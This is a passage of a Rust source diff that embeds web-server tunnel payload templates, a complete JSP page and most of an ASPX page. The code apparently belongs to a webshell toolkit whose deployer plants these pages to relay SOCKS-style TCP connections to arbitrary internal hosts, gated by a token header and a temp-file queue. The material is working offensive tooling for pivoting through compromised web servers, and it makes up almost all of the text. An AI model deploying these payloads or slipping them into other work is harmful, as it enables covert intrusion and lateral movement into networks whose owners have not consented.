@@ -1,0 +1,1714 @@
+//! P5 其它运行时隧道端点模板（JSP / ASPX / Python / Node）。
+//!
+//! 所有端点共享与 PHP 端点相同的 HTTP DualChannel 协议：
+//! `?op=ping|resolve|probe_stream|push|pull|stop|destroy|start` + `X-DSW-Tunnel-Token` 头。
+//! 非 PHP 端点当前实现旧版「每 pull 窗口」TCP 中继（无常驻 daemon）：
+//! `?op=start` 返回 `ok=false`，客户端自动回落非持久模式；SOCKS5 UDP/BIND 需常驻 daemon，
+//! 在非 PHP 端点上会回 `rep=0x07`，TCP CONNECT / `tunnel_forward_once` 正常可用。
+//!
+//! - **JSP**：单文件 JSP 页面，Servlet 容器直接执行；使用 `SocketChannel` 非阻塞中继。
+//! - **ASPX**：单文件 ASP.NET 页面（C#），IIS/ASP.NET 直接执行；`Socket` 非阻塞中继。
+//! - **Python**：CGI 脚本（`#!/usr/bin/env python3`）；部署后需可执行位（部署器尽力 chmod）。
+//! - **Node**：同时支持 CGI（`REQUEST_METHOD` 环境）与独立 HTTP 服务（`node endpoint.js [port]`）。
+
+/// 隧道端点运行时（按 Shell 协议或 endpoint 后缀判定）。
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum TunnelRuntime {
+    Php,
+    Jsp,
+    AspNet,
+    Python,
+    Node,
+}
+
+impl TunnelRuntime {
+    pub(crate) fn from_protocol_id(id: &str) -> Option<Self> {
+        match id {
+            "builtin.php.v1" => Some(Self::Php),
+            "builtin.jsp.v1" => Some(Self::Jsp),
+            "builtin.aspnet.v1" => Some(Self::AspNet),
+            "builtin.python.v1" => Some(Self::Python),
+            "builtin.node.v1" => Some(Self::Node),
+            _ => None,
+        }
+    }
+
+    pub(crate) fn from_endpoint(endpoint: &str) -> Option<Self> {
+        let path = endpoint
+            .split(['?', '#'])
+            .next()
+            .unwrap_or(endpoint)
+            .to_ascii_lowercase();
+        if path.ends_with(".php") {
+            Some(Self::Php)
+        } else if path.ends_with(".jsp") {
+            Some(Self::Jsp)
+        } else if path.ends_with(".aspx") || path.ends_with(".ashx") {
+            Some(Self::AspNet)
+        } else if path.ends_with(".py") {
+            Some(Self::Python)
+        } else if path.ends_with(".js") {
+            Some(Self::Node)
+        } else {
+            None
+        }
+    }
+
+    pub(crate) fn label(self) -> &'static str {
+        match self {
+            Self::Php => "PHP",
+            Self::Jsp => "JSP",
+            Self::AspNet => "ASPX",
+            Self::Python => "Python",
+            Self::Node => "Node",
+        }
+    }
+
+    pub(crate) fn extension(self) -> &'static str {
+        match self {
+            Self::Php => "php",
+            Self::Jsp => "jsp",
+            Self::AspNet => "aspx",
+            Self::Python => "py",
+            Self::Node => "js",
+        }
+    }
+}
+
+/// 生成非 PHP 运行时的隧道端点载荷（令牌只以 SHA-256 哈希嵌入）。
+pub(crate) fn build_payload(runtime: TunnelRuntime, token_hash: &str) -> Option<String> {
+    let template = match runtime {
+        TunnelRuntime::Jsp => JSP_TUNNEL_TEMPLATE,
+        TunnelRuntime::AspNet => ASPX_TUNNEL_TEMPLATE,
+        TunnelRuntime::Python => PYTHON_TUNNEL_TEMPLATE,
+        TunnelRuntime::Node => NODE_TUNNEL_TEMPLATE,
+        TunnelRuntime::Php => return None,
+    };
+    Some(template.replace("__TOKEN_HASH__", token_hash))
+}
+
+const JSP_TUNNEL_TEMPLATE: &str = r###"<%@ page language="java" session="false" trimDirectiveWhitespaces="true" import="java.io.*,java.net.*,java.security.*,java.nio.*,java.nio.channels.*,java.nio.charset.StandardCharsets,java.util.*" %><%!
+static final String TOKEN_HASH = "__TOKEN_HASH__";
+static final int MAX_FRAME = 16384;
+static final int INIT_WIN = 262144;
+static final int MAX_PUSH = 1048576;
+static final Object QLOCK = new Object();
+static final byte[] EMPTY = new byte[0];
+
+static String qBase() {
+    String dir = System.getProperty("java.io.tmpdir");
+    if (dir == null || dir.isEmpty()) dir = ".";
+    return dir + File.separator + "dsw_t_" + TOKEN_HASH.substring(0, 24);
+}
+static String toHex(byte[] data) {
+    StringBuilder sb = new StringBuilder();
+    for (int i = 0; i < data.length; i++) {
+        int v = data[i] & 255;
+        if (v < 16) sb.append('0');
+        sb.append(Integer.toHexString(v));
+    }
+    return sb.toString();
+}
+static boolean authToken(String token) {
+    if (token == null) return false;
+    try {
+        byte[] digest = MessageDigest.getInstance("SHA-256").digest(token.getBytes(StandardCharsets.UTF_8));
+        return MessageDigest.isEqual(toHex(digest).getBytes(StandardCharsets.US_ASCII),
+                TOKEN_HASH.getBytes(StandardCharsets.US_ASCII));
+    } catch (Exception e) {
+        return false;
+    }
+}
+static boolean appendQueue(String base, byte[] data) {
+    synchronized (QLOCK) {
+        FileOutputStream fos = null;
+        try {
+            fos = new FileOutputStream(base, true);
+            fos.write(data);
+            fos.flush();
+            return true;
+        } catch (Exception e) {
+            return false;
+        } finally {
+            if (fos != null) try { fos.close(); } catch (Exception e) {}
+        }
+    }
+}
+static byte[] takeQueue(String base) {
+    synchronized (QLOCK) {
+        RandomAccessFile raf = null;
+        try {
+            File file = new File(base);
+            if (!file.exists()) return EMPTY;
+            raf = new RandomAccessFile(file, "rw");
+            long len = raf.length();
+            if (len <= 0) return EMPTY;
+            byte[] data = new byte[(int) Math.min(len, 1024L * 1024L)];
+            int off = 0;
+            while (off < data.length) {
+                int n = raf.read(data, off, data.length - off);
+                if (n < 0) break;
+                off += n;
+            }
+            raf.setLength(0);
+            return off == data.length ? data : Arrays.copyOf(data, off);
+        } catch (Exception e) {
+            return EMPTY;
+        } finally {
+            if (raf != null) try { raf.close(); } catch (Exception e) {}
+        }
+    }
+}
+static int readI32(byte[] b, int off) {
+    return ((b[off] & 255) << 24) | ((b[off + 1] & 255) << 16)
+            | ((b[off + 2] & 255) << 8) | (b[off + 3] & 255);
+}
+static long readU32(byte[] b, int off) {
+    return (((long) readI32(b, off)) & 0xffffffffL);
+}
+static void putU32(ByteArrayOutputStream out, long value) {
+    int v = (int) value;
+    out.write((v >>> 24) & 255);
+    out.write((v >>> 16) & 255);
+    out.write((v >>> 8) & 255);
+    out.write(v & 255);
+}
+static byte[] u32(long value) {
+    byte[] b = new byte[4];
+    int v = (int) value;
+    b[0] = (byte) ((v >>> 24) & 255);
+    b[1] = (byte) ((v >>> 16) & 255);
+    b[2] = (byte) ((v >>> 8) & 255);
+    b[3] = (byte) (v & 255);
+    return b;
+}
+static void enc(ByteArrayOutputStream out, byte[] tid, int typ, int sid, int seq, byte[] payload) {
+    out.write(1);
+    out.write(typ);
+    out.write(0);
+    out.write(0);
+    if (tid != null && tid.length == 8) out.write(tid, 0, 8);
+    else out.write(new byte[8], 0, 8);
+    putU32(out, sid);
+    putU32(out, seq);
+    putU32(out, payload == null ? 0 : payload.length);
+    if (payload != null) out.write(payload, 0, payload.length);
+}
+static byte[] concat(byte[] a, byte[] b) {
+    if (a == null || a.length == 0) return b;
+    if (b == null || b.length == 0) return a;
+    byte[] out = new byte[a.length + b.length];
+    System.arraycopy(a, 0, out, 0, a.length);
+    System.arraycopy(b, 0, out, a.length, b.length);
+    return out;
+}
+static boolean badTarget(String target) {
+    if (target == null || target.isEmpty()) return true;
+    for (int i = 0; i < target.length(); i++) {
+        char c = target.charAt(i);
+        if (c <= 31 || Character.isWhitespace(c)) return true;
+    }
+    return false;
+}
+static class DswStream {
+    SocketChannel ch;
+    byte[] tid;
+    int sid;
+    int seq = 1;
+    long sendWindow;
+    long recvWindow = INIT_WIN;
+    long acked = 0;
+    ByteArrayOutputStream out = new ByteArrayOutputStream();
+    boolean clientFin = false;
+    boolean targetFin = false;
+    boolean shut = false;
+    DswStream(SocketChannel ch, byte[] tid, int sid, long sendWindow) {
+        this.ch = ch;
+        this.tid = tid;
+        this.sid = sid;
+        this.sendWindow = sendWindow;
+    }
+    void close() {
+        try { ch.close(); } catch (Exception e) {}
+    }
+}
+static DswStream openTarget(String target, byte[] tid, int sid, long pw) {
+    try {
+        String host;
+        int port;
+        if (target.startsWith("[")) {
+            int end = target.indexOf(']');
+            if (end <= 0) return null;
+            host = target.substring(1, end);
+            port = Integer.parseInt(target.substring(end + 2));
+        } else {
+            int idx = target.lastIndexOf(':');
+            if (idx <= 0) return null;
+            host = target.substring(0, idx);
+            port = Integer.parseInt(target.substring(idx + 1));
+        }
+        if (host.isEmpty() || port <= 0 || port > 65535) return null;
+        Socket socket = new Socket();
+        socket.connect(new InetSocketAddress(host, port), 5000);
+        SocketChannel ch = socket.getChannel();
+        if (ch == null) { socket.close(); return null; }
+        ch.configureBlocking(false);
+        return new DswStream(ch, tid, sid, pw);
+    } catch (Exception e) {
+        return null;
+    }
+}
+static String jsonEsc(String text) {
+    if (text == null) return "";
+    StringBuilder sb = new StringBuilder();
+    for (int i = 0; i < text.length(); i++) {
+        char c = text.charAt(i);
+        if (c == '"' || c == '\\') sb.append('\\').append(c);
+        else if (c == '\n') sb.append("\\n");
+        else if (c == '\r') sb.append("\\r");
+        else if (c == '\t') sb.append("\\t");
+        else if (c >= 32) sb.append(c);
+    }
+    return sb.toString();
+}
+%><%
+String tk = request.getHeader("X-DSW-Tunnel-Token");
+if (!authToken(tk)) {
+    response.setStatus(403);
+    response.setContentType("text/plain");
+    out.print("AUTH_FAIL");
+    return;
+}
+String op = request.getParameter("op");
+if (op == null || op.isEmpty()) op = "ping";
+String base = qBase();
+response.setHeader("Cache-Control", "no-store");
+response.setHeader("X-Accel-Buffering", "no");
+if (op.equals("ping")) {
+    response.setContentType("application/json");
+    out.print("{\"ok\":true,\"runtime\":\"jsp\"}");
+    return;
+}
+if (op.equals("start")) {
+    response.setContentType("application/json");
+    out.print("{\"ok\":false,\"error\":\"persistent daemon unavailable\"}");
+    return;
+}
+if (op.equals("resolve")) {
+    response.setContentType("application/json");
+    String host = request.getParameter("host");
+    if (host == null) host = "";
+    host = host.trim();
+    if (host.isEmpty() || host.length() > 253 || badTarget(host)) {
+        out.print("{\"ok\":false,\"error\":\"bad host\"}");
+        return;
+    }
+    LinkedHashSet<String> ips = new LinkedHashSet<String>();
+    try {
+        InetAddress[] all = InetAddress.getAllByName(host);
+        for (int i = 0; i < all.length; i++) {
+            String ip = all[i].getHostAddress();
+            int pct = ip.indexOf('%');
+            if (pct >= 0) ip = ip.substring(0, pct);
+            ips.add(ip);
+        }
+    } catch (Exception e) {}
+    StringBuilder sb = new StringBuilder();
+    sb.append("{\"ok\":true,\"ips\":[");
+    boolean first = true;
+    for (String ip : ips) {
+        if (!first) sb.append(',');
+        first = false;
+        sb.append('"').append(jsonEsc(ip)).append('"');
+    }
+    sb.append("]}");
+    out.print(sb.toString());
+    return;
+}
+if (op.equals("probe_stream")) {
+    response.setContentType("application/octet-stream");
+    ServletOutputStream so = response.getOutputStream();
+    so.write("DSW_PROBE:0\n".getBytes(StandardCharsets.UTF_8));
+    so.flush();
+    Thread.sleep(150);
+    so.write("DSW_PROBE:1\n".getBytes(StandardCharsets.UTF_8));
+    so.flush();
+    return;
+}
+if (op.equals("push")) {
+    response.setContentType("application/json");
+    if (!"POST".equalsIgnoreCase(request.getMethod())) {
+        out.print("{\"ok\":false,\"error\":\"POST required\"}");
+        return;
+    }
+    ByteArrayOutputStream bos = new ByteArrayOutputStream();
+    InputStream in = request.getInputStream();
+    byte[] buf = new byte[8192];
+    int n;
+    try {
+        while ((n = in.read(buf)) > 0) {
+            if (bos.size() + n > MAX_PUSH) {
+                out.print("{\"ok\":false,\"error\":\"too large\"}");
+                return;
+            }
+            bos.write(buf, 0, n);
+        }
+    } catch (Exception e) {}
+    byte[] body = bos.toByteArray();
+    boolean ok = appendQueue(base, body);
+    out.print("{\"ok\":" + ok + ",\"bytes\":" + body.length + "}");
+    return;
+}
+if (op.equals("stop")) {
+    response.setContentType("application/json");
+    try { FileOutputStream fos = new FileOutputStream(base + ".stop"); fos.write(49); fos.close(); } catch (Exception e) {}
+    out.print("{\"ok\":true}");
+    return;
+}
+if (op.equals("destroy")) {
+    response.setContentType("application/json");
+    synchronized (QLOCK) {
+        new File(base).delete();
+        new File(base + ".stop").delete();
+    }
+    out.print("{\"ok\":true}");
+    return;
+}
+if (!op.equals("pull")) {
+    response.setStatus(400);
+    response.setContentType("text/plain");
+    out.print("BAD_OP");
+    return;
+}
+int maxMs = 15000;
+try {
+    String ms = request.getParameter("max_ms");
+    if (ms != null) maxMs = Integer.parseInt(ms);
+} catch (Exception e) {}
+if (maxMs < 200) maxMs = 200;
+if (maxMs > 30000) maxMs = 30000;
+new File(base + ".stop").delete();
+response.setContentType("application/octet-stream");
+ServletOutputStream so = response.getOutputStream();
+so.flush();
+long deadline = System.currentTimeMillis() + maxMs;
+HashMap<Integer, DswStream> streams = new HashMap<Integer, DswStream>();
+byte[] inbuf = EMPTY;
+boolean sawOpen = false;
+while (System.currentTimeMillis() < deadline) {
+    if (new File(base + ".stop").exists()) break;
+    byte[] data = concat(inbuf, takeQueue(base));
+    int off = 0;
+    int total = data.length;
+    ByteArrayOutputStream pending = new ByteArrayOutputStream();
+    while (total - off >= 24) {
+        if ((data[off] & 255) != 1) { off = total; break; }
+        int typ = data[off + 1] & 255;
+        byte[] tid = Arrays.copyOfRange(data, off + 4, off + 12);
+        int sid = readI32(data, off + 12);
+        int seq = readI32(data, off + 16);
+        int plen = readI32(data, off + 20);
+        if (plen < 0 || plen > 65536 || off + 24 + plen > total) break;
+        byte[] payload = Arrays.copyOfRange(data, off + 24, off + 24 + plen);
+        off += 24 + plen;
+        if (typ == 7) { enc(pending, tid, 7, 0, 0, EMPTY); continue; }
+        if (typ == 1) {
+            sawOpen = true;
+            if (streams.containsKey(sid) || plen < 4) { enc(pending, tid, 6, sid, 0, EMPTY); continue; }
+            long pw = readU32(payload, 0);
+            String target = new String(payload, 4, plen - 4, StandardCharsets.UTF_8).trim();
+            if (badTarget(target)) { enc(pending, tid, 6, sid, 0, EMPTY); continue; }
+            DswStream st = openTarget(target, tid, sid, pw);
+            if (st == null) { enc(pending, tid, 6, sid, 0, EMPTY); continue; }
+            streams.put(sid, st);
+            enc(pending, tid, 2, sid, 0, u32(INIT_WIN));
+            continue;
+        }
+        DswStream st = streams.get(sid);
+        if (st == null) continue;
+        if (typ == 3) {
+            st.recvWindow -= plen;
+            st.out.write(payload, 0, plen);
+        } else if (typ == 4 && plen == 4) {
+            st.sendWindow += readU32(payload, 0);
+        } else if (typ == 5) {
+            st.clientFin = true;
+        } else if (typ == 6) {
+            st.close();
+            streams.remove(sid);
+        }
+    }
+    if (off < total) inbuf = Arrays.copyOfRange(data, off, total); else inbuf = EMPTY;
+    Iterator<Map.Entry<Integer, DswStream>> it = streams.entrySet().iterator();
+    while (it.hasNext()) {
+        DswStream st = it.next().getValue();
+        if (st.out.size() > 0) {
+            byte[] arr = st.out.toByteArray();
+            st.out.reset();
+            try {
+                ByteBuffer wb = ByteBuffer.wrap(arr);
+                int written = st.ch.write(wb);
+                if (written > 0) {
+                    st.acked += written;
+                    if (written < arr.length) st.out.write(arr, written, arr.length - written);
+                    if (st.acked >= INIT_WIN / 2) {
+                        long delta = st.acked;
+                        st.acked = 0;
+                        st.recvWindow += delta;
+                        enc(pending, st.tid, 4, st.sid, 0, u32(delta));
+                    }
+                }
+            } catch (Exception e) {
+                enc(pending, st.tid, 6, st.sid, 0, EMPTY);
+                st.close();
+                it.remove();
+                continue;
+            }
+        }
+        if (st.clientFin && st.out.size() == 0 && !st.shut) {
+            try { st.ch.socket().shutdownOutput(); } catch (Exception e) {}
+            st.shut = true;
+        }
+        if (!st.targetFin && st.sendWindow > 0) {
+            try {
+                int want = (int) Math.min(MAX_FRAME, st.sendWindow);
+                ByteBuffer rb = ByteBuffer.allocate(want);
+                int n = st.ch.read(rb);
+                if (n < 0) {
+                    enc(pending, st.tid, 5, st.sid, st.seq++, EMPTY);
+                    st.targetFin = true;
+                } else if (n > 0) {
+                    st.sendWindow -= n;
+                    enc(pending, st.tid, 3, st.sid, st.seq++, Arrays.copyOf(rb.array(), n));
+                }
+            } catch (Exception e) {
+                enc(pending, st.tid, 6, st.sid, 0, EMPTY);
+                st.close();
+                it.remove();
+                continue;
+            }
+        }
+        if (st.targetFin && st.clientFin && st.out.size() == 0) {
+            st.close();
+            it.remove();
+        }
+    }
+    if (pending.size() > 0) {
+        so.write(pending.toByteArray());
+        so.flush();
+    }
+    if (sawOpen && streams.isEmpty()) break;
+    try { Thread.sleep(10); } catch (Exception e) {}
+}
+for (DswStream st : streams.values()) st.close();
+so.flush();
+return;
+%>"###;
+
+const ASPX_TUNNEL_TEMPLATE: &str = r###"<%@ Page Language="C#" ValidateRequest="false" %><%@ Import Namespace="System" %><%@ Import Namespace="System.IO" %><%@ Import Namespace="System.Net" %><%@ Import Namespace="System.Net.Sockets" %><%@ Import Namespace="System.Security.Cryptography" %><%@ Import Namespace="System.Text" %><%@ Import Namespace="System.Collections.Generic" %><%@ Import Namespace="System.Threading" %><script runat="server">
+static readonly string TOKEN_HASH = "__TOKEN_HASH__";
+const int DSW_MAX_FRAME = 16384;
+const int DSW_INIT_WIN = 262144;
+const int DSW_MAX_PUSH = 1048576;
+static readonly object DswQLock = new object();
+
+static string DswQBase() {
+    return Path.Combine(Path.GetTempPath(), "dsw_t_" + TOKEN_HASH.Substring(0, 24));
+}
+static string DswToHex(byte[] data) {
+    StringBuilder sb = new StringBuilder(data.Length * 2);
+    for (int i = 0; i < data.Length; i++) sb.Append(data[i].ToString("x2"));
+    return sb.ToString();
+}
+static bool DswAuth(string token) {
+    if (string.IsNullOrEmpty(token)) return false;
+    using (SHA256 sha = SHA256.Create()) {
+        string got = DswToHex(sha.ComputeHash(Encoding.UTF8.GetBytes(token)));
+        byte[] a = Encoding.ASCII.GetBytes(got);
+        byte[] b = Encoding.ASCII.GetBytes(TOKEN_HASH);
+        int diff = a.Length ^ b.Length;
+        int n = Math.Min(a.Length, b.Length);
+        for (int i = 0; i < n; i++) diff |= a[i] ^ b[i];
+        return diff == 0;
+    }
+}
+static bool DswAppendQueue(string basePath, byte[] data) {
+    lock (DswQLock) {
+        try {
+            using (FileStream fs = new FileStream(basePath, FileMode.Append, FileAccess.Write, FileShare.ReadWrite)) {
+                fs.Write(data, 0, data.Length);
+            }
+            return true;
+        } catch (Exception) { return false; }
+    }
+}
+static byte[] DswTakeQueue(string basePath) {
+    lock (DswQLock) {
+        try {
+            if (!File.Exists(basePath)) return new byte[0];
+            byte[] data = File.ReadAllBytes(basePath);
+            File.WriteAllBytes(basePath, new byte[0]);
+            return data;
+        } catch (Exception) { return new byte[0]; }
+    }
+}
+static int DswReadI32(byte[] b, int off) {
+    return ((b[off] & 255) << 24) | ((b[off + 1] & 255) << 16)
+        | ((b[off + 2] & 255) << 8) | (b[off + 3] & 255);
+}
+static long DswReadU32(byte[] b, int off) {
+    return ((long)(uint)DswReadI32(b, off)) & 0xffffffffL;
+}
+static void DswPutU32(List<byte> buf, long value) {
+    uint v = (uint)value;
+    buf.Add((byte)((v >> 24) & 255));
+    buf.Add((byte)((v >> 16) & 255));
+    buf.Add((byte)((v >> 8) & 255));
+    buf.Add((byte)(v & 255));
+}
+static byte[] DswU32(long value) {
+    byte[] b = new byte[4];
+    uint v = (uint)value;
+    b[0] = (byte)((v >> 24) & 255);
+    b[1] = (byte)((v >> 16) & 255);
+    b[2] = (byte)((v >> 8) & 255);
+    b[3] = (byte)(v & 255);
+    return b;
+}
+static void DswEnc(List<byte> buf, byte[] tid, int typ, int sid, int seq, byte[] payload) {
+    buf.Add(1); buf.Add((byte)typ); buf.Add(0); buf.Add(0);
+    if (tid != null && tid.Length == 8) buf.AddRange(tid); else buf.AddRange(new byte[8]);
+    DswPutU32(buf, sid);
+    DswPutU32(buf, seq);
+    DswPutU32(buf, payload == null ? 0 : payload.Length);
+    if (payload != null && payload.Length > 0) buf.AddRange(payload);
+}
+static byte[] DswConcat(byte[] a, byte[] b) {
+    if (a == null || a.Length == 0) return b;
+    if (b == null || b.Length == 0) return a;
+    byte[] o = new byte[a.Length + b.Length];
+    Array.Copy(a, 0, o, 0, a.Length);
+    Array.Copy(b, 0, o, a.Length, b.Length);
+    return o;
+}
+static bool DswBadTarget(string target) {
+    if (string.IsNullOrEmpty(target)) return true;
+    for (int i = 0; i < target.Length; i++) {
+        char c = target[i];
+        if (c <= 31 || char.IsWhiteSpace(c)) return true;
+    }
+    return false;
+}
+class DswStream {
+    public Socket Sock;
+    public byte[] Tid;
+    public int Sid;
+    public int Seq = 1;
+    public long SendWindow;
+    public long RecvWindow = DSW_INIT_WIN;
+    public long Acked = 0;
+    public MemoryStream Out = new MemoryStream();
+    public bool ClientFin = false;
+    public bool TargetFin = false;
+    public bool Shut = false;
+    public DswStream(Socket sock, byte[] tid, int sid, long sendWindow) {
+        Sock = sock; Tid = tid; Sid = sid; SendWindow = sendWindow;
+    }
+    public void Close() {
+        try { Sock.Close(); } catch (Exception) {}
+    }
+}
+static DswStream DswOpenTarget(string target, byte[] tid, int sid, long pw) {
+    string host;
+    int port;
+    try {
+        if (target.StartsWith("[")) {
+            int end = target.IndexOf(']');
+            if (end <= 0) return null;
+            host = target.Substring(1, end - 1);
+            port = int.Parse(target.Substring(end + 2));
+        } else {
+            int idx = target.LastIndexOf(':');
+            if (idx <= 0) return null;
+            host = target.Substring(0, idx);
+            port = int.Parse(target.Substring(idx + 1));
+        }
+        if (string.IsNullOrEmpty(host) || port <= 0 || port > 65535) return null;
+        IPAddress[] addrs = Dns.GetHostAddresses(host);
+        for (int i = 0; i < addrs.Length; i++) {
+            Socket s = new Socket(addrs[i].AddressFamily, SocketType.Stream, ProtocolType.Tcp);
+            try {
+                IAsyncResult ar = s.BeginConnect(addrs[i], port, null, null);
+                if (!ar.AsyncWaitHandle.WaitOne(5000, false)) { s.Close(); continue; }
+                s.EndConnect(ar);
+                s.Blocking = false;
+                return new DswStream(s, tid, sid, pw);
+            } catch (Exception) {
+                try { s.Close(); } catch (Exception) {}
+            }
+        }
+        return null;
+    } catch (Exception) { return null; }
+}
+static string DswJsonStr(string text) {
+    if (text == null) return "";
+    StringBuilder sb = new StringBuilder();
+    for (int i = 0; i < text.Length; i++) {
+        char c = text[i];
+        if (c == '"' || c == '\\') sb.Append('\\').Append(c);
+        else if (c == '\n') sb.Append("\\n");
+        else if (c == '\r') sb.Append("\\r");
+        else if (c == '\t') sb.Append("\\t");
+        else if (c >= 32) sb.Append(c);
+    }
+    return sb.ToString();
+}
+void DswProcess() {
+    string tk = Request.Headers["X-DSW-Tunnel-Token"];
+    if (!DswAuth(tk)) {
+        Response.StatusCode = 403;
+        Response.ContentType = "text/plain";
+        Response.Write("AUTH_FAIL");
+        return;
+    }
+    string op = Request.QueryString["op"];
+    if (string.IsNullOrEmpty(op)) op = "ping";
+    string basePath = DswQBase();
+    Response.AddHeader("Cache-Control", "no-store");
+    Response.AddHeader("X-Accel-Buffering", "no");
+    if (op == "ping") {
+        Response.ContentType = "application/json";
+        Response.Write("{\"ok\":true,\"runtime\":\"aspx\"}");
+        return;
+    }
+    if (op == "start") {
+        Response.ContentType = "application/json";
+        Response.Write("{\"ok\":false,\"error\":\"persistent daemon unavailable\"}");
+        return;
+    }
+    if (op == "resolve") {
+        Response.ContentType = "application/json";
+        string host = (Request.QueryString["host"] ?? "").Trim();
+        if (host.Length == 0 || host.Length > 253 || DswBadTarget(host)) {
+            Response.Write("{\"ok\":false,\"error\":\"bad host\"}");
+            return;
+        }
+        List<string> ips = new List<string>();
+        try {
+            IPAddress[] all = Dns.GetHostAddresses(host);
+            for (int i = 0; i < all.Length; i++) {
+                string ip = all[i].ToString();
+                if (!ips.Contains(ip)) ips.Add(ip);
+            }
+        } catch (Exception) {}
+        StringBuilder sb = new StringBuilder();
+        sb.Append("{\"ok\":true,\"ips\":[");
+        for (int i = 0; i < ips.Count; i++) {
+            if (i > 0) sb.Append(',');
+            sb.Append('"').Append(DswJsonStr(ips[i])).Append('"');
+        }
+        sb.Append("]}");
+        Response.Write(sb.ToString());
+        return;
+    }
+    if (op == "probe_stream") {
+        Response.ContentType = "application/octet-stream";
+        Response.BufferOutput = false;
+        Response.BinaryWrite(Encoding.UTF8.GetBytes("DSW_PROBE:0\n"));
+        Response.Flush();
+        Thread.Sleep(150);
+        Response.BinaryWrite(Encoding.UTF8.GetBytes("DSW_PROBE:1\n"));
+        Response.Flush();
+        return;
+    }
+    if (op == "push") {
+        Response.ContentType = "application/json";
+        if (!"POST".Equals(Request.HttpMethod, StringComparison.OrdinalIgnoreCase)) {
+            Response.Write("{\"ok\":false,\"error\":\"POST required\"}");
+            return;
+        }
+        MemoryStream ms = new MemoryStream();
+        byte[] rbuf = new byte[8192];
+        int n;
+        int total = 0;
+        while ((n = Request.InputStream.Read(rbuf, 0, rbuf.Length)) > 0) {
+            total += n;
+            if (total > DSW_MAX_PUSH) {
+                Response.Write("{\"ok\":false,\"error\":\"too large\"}");
+                return;
+            }
+            ms.Write(rbuf, 0, n);
+        }
+        byte[] body = ms.ToArray();
+        bool ok = DswAppendQueue(basePath, body);
+        Response.Write("{\"ok\":" + (ok ? "true" : "false") + ",\"bytes\":" + body.Length + "}");
+        return;
+    }
+    if (op == "stop") {
+        Response.ContentType = "application/json";
+        try { File.WriteAllText(basePath + ".stop", "1"); } catch (Exception) {}
+        Response.Write("{\"ok\":true}");
+        return;
+    }
+    if (op == "destroy") {
+        Response.ContentType = "application/json";
+        lock (DswQLock) {
+            try { if (File.Exists(basePath)) File.Delete(basePath); } catch (Exception) {}
+            try { if (File.Exists(basePath + ".stop")) File.Delete(basePath + ".stop"); } catch (Exception) {}
+        }
+        Response.Write("{\"ok\":true}");
+        return;
+    }
+    if (op != "pull") {
+        Response.StatusCode = 400;
+        Response.ContentType = "text/plain";
+        Response.Write("BAD_OP");
+        return;
+    }
+    int maxMs = 15000;
+    int parsedMs = 0;
+    if (int.TryParse(Request.QueryString["max_ms"], out parsedMs)) maxMs = parsedMs;
+    if (maxMs < 200) maxMs = 200;
+    if (maxMs > 30000) maxMs = 30000;
+    try { if (File.Exists(basePath + ".stop")) File.Delete(basePath + ".stop"); } catch (Exception) {}
+    Response.ContentType = "application/octet-stream";
+    Response.BufferOutput = false;
+    Response.Flush();
+    DateTime deadline = DateTime.UtcNow.AddMilliseconds(maxMs);
+    Dictionary<int, DswStream> streams = new Dictionary<int, DswStream>();
+    byte[] inbuf = new byte[0];
+    bool sawOpen = false;
+    while (DateTime.UtcNow < deadline) {
+        if (File.Exists(basePath + ".stop")) break;
+        byte[] data = DswConcat(inbuf, DswTakeQueue(basePath));
+        int off = 0;
+        int totalLen = data.Length;
+        List<byte> pending = new List<byte>();
+        while (totalLen - off >= 24) {
+            if ((data[off] & 255) != 1) { off = totalLen; break; }
+            int typ = data[off + 1] & 255;
+            byte[] tid = new byte[8];
+            Array.Copy(data, off + 4, tid, 0, 8);
+            int sid = DswReadI32(data, off + 12);
+            int seq = DswReadI32(data, off + 16);
+            int plen = DswReadI32(data, off + 20);
+            if (plen < 0 || plen > 65536 || off + 24 + plen > totalLen) break;
+            byte[] payload = new byte[plen];
+            Array.Copy(data, off + 24, payload, 0, plen);
+            off += 24 + plen;
+            if (typ == 7) { DswEnc(pending, tid, 7, 0, 0, null); continue; }
+            if (typ == 1) {
+                sawOpen = true;
+                if (streams.ContainsKey(sid) || plen < 4) { DswEnc(pending, tid, 6, sid, 0, null); continue; }
+                long pw = DswReadU32(payload, 0);
+                string target = Encoding.UTF8.GetString(payload, 4, plen - 4).Trim();
+                if (DswBadTarget(target)) { DswEnc(pending, tid, 6, sid, 0, null); continue; }
+                DswStream opened = DswOpenTarget(target, tid, sid, pw);
+                if (opened == null) { DswEnc(pending, tid, 6, sid, 0, null); continue; }
+                streams[sid] = opened;
+                DswEnc(pending, tid, 2, sid, 0, DswU32(DSW_INIT_WIN));
+                continue;
+            }
+            if (!streams.ContainsKey(sid)) continue;
+            DswStream st = streams[sid];
+            if (typ == 3) {
+                st.RecvWindow -= plen;
+                st.Out.Write(payload, 0, plen);
+            } else if (typ == 4 && plen == 4) {
+                st.SendWindow += DswReadU32(payload, 0);
+            } else if (typ == 5) {
+                st.ClientFin = true;
+            } else if (typ == 6) {
+                st.Close();
+                streams.Remove(sid);
+            }
+        }
+        if (off < totalLen) {
+            byte[] rest = new byte[totalLen - off];
+            Array.Copy(data, off, rest, 0, rest.Length);
+            inbuf = rest;
+        } else inbuf = new byte[0];
+        List<int> keys = new List<int>(streams.Keys);
+        for (int ki = 0; ki < keys.Count; ki++) {
+            int sid = keys[ki];
+            if (!streams.ContainsKey(sid)) continue;
+            DswStream st = streams[sid];
+            if (st.Out.Length > 0) {
+                byte[] arr = st.Out.ToArray();
+                try {
+                    int written = st.Sock.Send(arr, 0, arr.Length, SocketFlags.None);
+                    if (written > 0) {
+                        st.Out.SetLength(0);
+                        if (written < arr.Length) st.Out.Write(arr, written, arr.Length - written);
+                        st.Acked += written;
+                        if (st.Acked >= DSW_INIT_WIN / 2) {
+                            long delta = st.Acked;
+                            st.Acked = 0;
+                            st.RecvWindow += delta;
+                            DswEnc(pending, st.Tid, 4, st.Sid, 0, DswU32(delta));
+                        }
+                    }
+                } catch (SocketException se) {
+                    if (se.SocketErrorCode != SocketError.WouldBlock) {
+                        DswEnc(pending, st.Tid, 6, st.Sid, 0, null);
+                        st.Close();
+                        streams.Remove(sid);
+                        continue;
+                    }
+                }
+            }
+            if (st.ClientFin && st.Out.Length == 0 && !st.Shut) {
+                try { st.Sock.Shutdown(SocketShutdown.Send); } catch (Exception) {}
+                st.Shut = true;
+            }
+            if (!st.TargetFin && st.SendWindow > 0) {
+                int want = (int)Math.Min(DSW_MAX_FRAME, st.SendWindow);
+                byte[] rbuf = new byte[want];
+                try {
+                    int got = st.Sock.Receive(rbuf, 0, want, SocketFlags.None);
